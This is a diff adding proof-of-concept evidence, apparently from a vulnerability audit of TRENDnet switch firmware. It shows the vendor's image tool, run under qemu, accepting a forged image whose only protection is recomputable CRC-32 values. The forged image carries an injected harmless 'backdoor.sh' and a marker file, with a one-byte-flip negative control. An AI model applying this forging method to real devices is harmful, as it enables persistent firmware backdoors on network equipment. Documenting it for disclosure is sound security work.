@@ -1,0 +1,38 @@
+### Level 2 (qemu-user) evidence: vendor CreateImage (rootfs/bin/CreateImage, MIPS32 BE, uClibc) run under qemu-mips
+
+$ qemu-mips -L rootfs rootfs/bin/CreateImage -g 09600001 -d $R/_work/forged/forged.imag -o $R/_work/ci_forged
+magic number: 0x9600001
+header crc: 0x4ce6af5b
+date: 2022/8/31 14:24
+filesize: 21084160
+company: senao
+Data crc: 0x8a9faa0e
+version: 1.00.02
+Module: IMG-1.00.02
+Model: =Üyb„óÀ
+exit=0
+$ cat $R/_work/ci_forged/file_info.txt
+Filename: forged.imag
+magic number: 0x09600001
+date: 2022/8/31 14:24
+size: 21084160
+Vendor: senao
+version: 1.00.02
+module: IMG-1.00.02
+$ sha256sum $R/_work/ci_forged/TEG-RTL93xx.image  (payload extracted by CreateImage = inner tar)
+60a17b13365a6050d77c5f861aa3f2c27b48270ddadac9f1c32308257ca47344  /home/tangzhizhuo/FirmwareUpdateAudit/cve_reports/TRENDnet/TEG-7124WS__B12-27/_work/ci_forged/TEG-RTL93xx.image
+
+### negative control: same forged image with ONE payload byte flipped (CRC32 no longer matches)
+$ qemu-mips -L rootfs rootfs/bin/CreateImage -g 09600001 -d $R/_work/forged/forged_bad.imag -o $R/_work/ci_bad
+strerror:Invalid argument
+exit=1
+0
+
+### forged .bix structure check (attacker payload really is a bootable kernel+initramfs image)
+bix hdr: 93000000c1bfc735630f6f1801414c5780000000802c4ad0cd930f7905050203494d472d312e30302e3032200000000000000000000000000000000000000000
+bix header crc ok: True  data crc ok: True
+initramfs cpio bytes: 80301616
+  etc/rc copy 0 10549 bytes marker=False
+  etc/rc copy 1 10640 bytes marker=True
+  backdoor_marker.txt copy 0 85 bytes b'B12-27 PoC: this file was injected by an attacker who only recomputed CRC-32 values.\n'
+  bin/backdoor.sh copy 0 80 bytes b'#!/bin/sh\n# attacker payload (harmless PoC marker)\necho backdoor > /dev/console\n'
